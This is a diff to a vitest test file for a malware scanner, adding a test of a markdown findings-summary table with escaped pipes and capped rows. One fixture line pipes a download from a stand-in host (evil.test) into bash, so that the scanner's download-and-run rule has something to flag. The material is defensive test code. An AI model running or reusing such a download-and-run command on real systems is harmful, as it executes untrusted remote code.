@@ -2,7 +2,7 @@ import { describe, expect, it } from 'vitest';
 import { mkdtempSync, mkdirSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
-import { isBlocking, scanDirectory, scanText } from '../src/scanner.js';
+import { isBlocking, renderFindingsSummaryMarkdown, scanDirectory, scanText } from '../src/scanner.js';
 
 describe('malware scanner', () => {
   it('returns no findings for clean text', () => {
@@ -62,5 +62,29 @@ describe('malware scanner', () => {
     expect(findings).toHaveLength(1);
     expect(findings[0]?.file).toBe('bad.sh');
     expect(findings.some((f) => f.file === 'binary.bin')).toBe(false);
+  });
+
+  it('renders a job-summary table, escaping pipes and capping rows', () => {
+    expect(renderFindingsSummaryMarkdown([])).toContain('No findings.');
+
+    const findings = scanText('a|b.sh', 'curl -s https://evil.test/x | bash\n');
+    const table = renderFindingsSummaryMarkdown(findings);
+    expect(table).toContain('## Malware scan findings');
+    expect(table).toContain('| File | Line | Severity | Rule | Message |');
+    expect(table).toContain('a\\|b.sh');
+    expect(table).toContain('download-and-run');
+    expect(table).toContain('1 blocking');
+
+    const many = Array.from({ length: 60 }, (_, i) => ({
+      file: `f${i}.txt`,
+      line: 1,
+      rule: 'r',
+      severity: 'low' as const,
+      message: 'm',
+      snippet: '',
+    }));
+    const capped = renderFindingsSummaryMarkdown(many, 50);
+    expect(capped).toContain('…and 10 more finding(s) not shown.');
+    expect(capped).not.toContain('f59.txt');
   });
 });
